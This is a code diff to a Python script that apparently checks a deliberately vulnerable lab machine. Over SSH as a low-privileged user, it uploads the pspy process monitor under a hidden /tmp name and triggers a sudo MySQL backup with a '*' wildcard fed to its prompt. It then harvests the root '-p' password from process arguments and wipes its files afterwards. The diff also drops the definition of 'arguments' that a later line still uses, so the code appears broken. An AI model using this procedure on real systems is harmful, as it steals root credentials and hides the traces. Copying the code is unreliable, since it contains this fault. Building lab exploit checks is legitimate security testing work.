@@ -56,30 +56,32 @@ def main() -> None:
         # Observe the real mysql/mysqldump argv from an unprivileged SSH
         # session while the backup task runs. This is the intended disclosure;
         # do not read /root/.creds or the credential release manifest.
-        monitor_command = (
-            "for i in $(seq 1 2000); do "
-            "for p in /proc/[0-9]*; do "
-            "IFS= read -r comm < \"$p/comm\" 2>/dev/null || continue; "
-            "case \"$comm\" in mysql|mysqldump|mariadb|mariadb-dump) "
-            "args=$(tr '\\0' ' ' < \"$p/cmdline\" 2>/dev/null) || continue; "
-            "case \"$args\" in *' -p'*) printf '%s\\n' \"$args\";; esac;; "
-            "esac; done; sleep 0.01; done"
-        )
-        _monitor_stdin, monitor_stdout, _monitor_stderr = client.exec_command(
-            monitor_command, timeout=60
-        )
-        observed: list[bytes] = []
-        reader_errors: list[Exception] = []
+        pspy_path = Path(os.environ.get("PSPY_PATH", ""))
+        require(pspy_path.is_file(), "pinned pspy binary is missing from the attacker test environment")
+        sftp = client.open_sftp()
+        sftp.put(str(pspy_path), "/tmp/.pspy64")
+        sftp.close()
+        client.exec_command("chmod 0700 /tmp/.pspy64 && rm -f /tmp/.pspy.log", timeout=10)
 
-        def collect() -> None:
-            try:
-                observed.extend(monitor_stdout.readlines())
-            except Exception as exc:
-                reader_errors.append(exc)
+        monitor_command = "nohup /tmp/.pspy64 -p -i 1 > /tmp/.pspy.log 2>&1 </dev/null & echo $!"
+        _monitor_stdin, monitor_stdout, _monitor_stderr = client.exec_command(monitor_command, timeout=10)
+        monitor_pid_output = monitor_stdout.read()
+        monitor_pid_text = monitor_pid_output.decode("utf-8", "replace") if hasattr(monitor_pid_output, "decode") else str(monitor_pid_output)
+        monitor_pid = monitor_pid_text.strip().splitlines()[-1]
+        require(monitor_pid.isdigit(), "could not start the unprivileged pspy process monitor: " + monitor_pid_text[-500:])
 
-        reader = threading.Thread(target=collect, daemon=True)
-        reader.start()
-        time.sleep(0.15)
+        ready_command = (
+            "for i in $(seq 1 100); do "
+            "grep -q 'Inotify watchers set up' /tmp/.pspy.log && exit 0; "
+            "sleep 0.1; done; exit 1"
+        )
+        _ready_stdin, ready_stdout, _ready_stderr = client.exec_command(ready_command, timeout=15)
+        ready_status = ready_stdout.channel.recv_exit_status()
+        if ready_status != 0:
+            _log_stdin, log_stdout, _log_stderr = client.exec_command("cat /tmp/.pspy.log 2>/dev/null || true", timeout=5)
+            log_output = log_stdout.read()
+            log_text = log_output.decode("utf-8", "replace") if hasattr(log_output, "decode") else str(log_output)
+            raise RuntimeError("pspy did not initialize its unprivileged inotify watchers: " + log_text[-1200:])
 
         backup_stdin, backup_stdout, _backup_stderr = client.exec_command(
             "sudo -S -p '' /opt/scripts/mysql-backup.sh",
@@ -106,8 +108,7 @@ def main() -> None:
             + backup_buffer.decode("utf-8", "replace")[-1200:],
         )
 
-        # sudo may flush terminal input after reading its own password. Send
-        # the wildcard only after the backup script's prompt is observable.
+        # sudo flushes pending terminal input after its own password check.
         backup_stdin.write("*\n")
         backup_stdin.flush()
         backup_channel.shutdown_write()
@@ -130,21 +131,35 @@ def main() -> None:
             "the real backup task did not complete: " + backup_output[-1600:],
         )
 
-        reader.join(timeout=45)
-        require(not reader.is_alive(), "process monitor did not finish its observation window")
-        require(not reader_errors, "process monitor channel failed: " + str(reader_errors[-1] if reader_errors else ""))
-        try:
-            monitor_stdout.channel.close()
-        except Exception:
-            pass
+        time.sleep(0.5)
+        _stop_stdin, stop_stdout, _stop_stderr = client.exec_command(
+            "kill " + monitor_pid + " 2>/dev/null || true; sleep 0.1; cat /tmp/.pspy.log 2>/dev/null || true",
+            timeout=10,
+        )
+        pspy_output = stop_stdout.read()
+        pspy_log = pspy_output.decode("utf-8", "replace") if hasattr(pspy_output, "decode") else str(pspy_output)
+        client.exec_command("rm -f /tmp/.pspy64 /tmp/.pspy.log", timeout=5)
 
-        arguments = "\n".join(line.decode("utf-8", "replace") if hasattr(line, "decode") else line for line in observed)
-        passwords = re.findall(r"(?:^|\s)-p([^\s]+)", arguments)
-        passwords = [value for value in passwords if value and value != "''"]
-        require(passwords, "could not observe mysql/mysqldump password argument through process inspection")
+        database_commands = [
+            line for line in pspy_log.splitlines()
+            if "CMD: UID=0" in line
+            and re.search(r"\b(mysql|mysqldump|mariadb|mariadb-dump)\b", line)
+        ]
+        passwords = []
+        for line in database_commands:
+            match = re.search(r"(?:^|\s)-p([^\s]+)", line)
+            if match:
+                passwords.append(match.group(1))
+        require(
+            passwords,
+            "pspy did not observe a root MySQL client password argument: " + pspy_log[-1600:],
+        )
         recovered_root = passwords[0]
-        require(all(value == recovered_root for value in passwords),
-                "mysql and mysqldump exposed inconsistent credentials")
+        require(
+            all(value == recovered_root for value in passwords),
+            "mysql and mysqldump exposed inconsistent credentials",
+        )
+        print("PSPY_CAPTURED_DATABASE_CLIENTS=" + str(len(passwords)), flush=True)
         print("PASS: real backup execution exposed the attached -p credential in process arguments", flush=True)
 
         redacted_arguments = re.sub(r"(-p)[^\\s]+", r"\\1[REDACTED]", arguments)
